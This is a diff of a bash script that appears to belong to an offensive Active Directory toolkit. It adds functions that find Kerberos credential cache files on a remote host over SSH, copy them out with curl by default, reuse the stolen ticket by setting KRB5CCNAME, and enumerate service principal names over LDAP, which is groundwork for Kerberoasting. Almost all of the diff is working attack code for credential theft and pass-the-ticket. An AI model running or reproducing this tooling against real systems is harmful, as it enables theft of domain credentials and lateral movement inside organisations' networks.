@@ -158,7 +158,7 @@ run_nauth() {
 
 }
 
-enumerate_kerberos() {
+enumerate_spns_kerberos_old() {
     echo 'ls -al /tmp | grep krb5cc'
     echo 'export KRB5CCNAME=$(ls -t /tmp/krb5cc_* | head -n 1)'
     if [[ -z "$target_hostname" ]]; then
@@ -183,15 +183,61 @@ get_krb5cc_file_via_ssh_identity() {
         echo "username is not set for SSH identity"
         return 1
     fi
+    local grep_username_option=""
+    if [[ ! -z $kerberos_target_username ]]; then
+        grep_username_option=" | grep $kerberos_target_username "
+    fi
     create_ssh_keys
-    local command="ls -al /tmp | grep krb5cc | grep -oP \"\Kkrb5cc.*\""
+    local command="ls -al /tmp | grep krb5cc $grep_username_option | grep -oP \"\Kkrb5cc.*\""
     run_ssh_identity  "$command" | tee output.txt
     target_krb5cc_filename=krb5cc_filename.txt
     cat output.txt | tail -n 1 > "$target_krb5cc_filename"
     target_krb5cc_file=$(cat "$target_krb5cc_filename")
-    local upload_method="curl"
+    if [[ -z $upload_method ]]; then
+        local upload_method="curl"
+    fi
     command=$(upload_file_linux $target_krb5cc_file "/tmp/$target_krb5cc_file")
     run_ssh_identity  "$command" 
+}
+
+enumerate_spn_kerberos() {
+    if [[ -z $KRB5CCNAME ]]; then
+        echo "KRB5CCNAME is not set."
+        return 1
+    fi
+    if [[ -z $target_dc ]]; then
+        echo "target_dc is not set."
+        return 1
+    fi
+    if [[ -z $domain_fqdn ]]; then
+        domain_fqdn=$(klist $KRB5CCNAME | grep "Default principal" | awk -F '@' '{print $2}')
+        echo "Derived domain_fqdn from KRB5CCNAME: $domain_fqdn"
+    fi
+    if [[ -z $username ]]; then
+        username=$(klist $KRB5CCNAME | grep "Default principal" | awk -F ': ' '{print $2}' | awk -F '@' '{print $1}')
+        echo "Derived username from KRB5CCNAME: $username"
+    fi
+    local bind_dn="dc=$(echo $domain_fqdn | sed 's/\./,dc=/g')"
+    local command="KRB5CCNAME=$KRB5CCNAME ldapsearch -Y GSSAPI -H ldap://$target_dc.$domain_fqdn -D \"$username@$domain_fqdn\" -b \"$bind_dn\" \"servicePrincipalName=*\" servicePrincipalName"
+    echo "Executing command: $command"
+    eval "$command"
+
+}
+
+exploit_cached_kerberos_simple() {
+    if [[ -z $target_krb5cc_filename ]]; then
+        target_krb5cc_filename=krb5cc_filename.txt
+        echo "target_krb5cc_filename is not set. Using default: $target_krb5cc_filename"
+    fi
+    if [[ -f $target_krb5cc_filename ]]; then
+        target_krb5cc_file=$(cat $target_krb5cc_filename)
+        echo "Found target_krb5cc_file: $target_krb5cc_file"
+    fi
+    if [[ -z $target_krb5cc_file ]]; then
+        echo "target_krb5cc_file is not set."
+        return 1
+    fi    
+    KRB5CCNAME="$target_krb5cc_file"
 }
 
 exploit_cached_kerberos() {
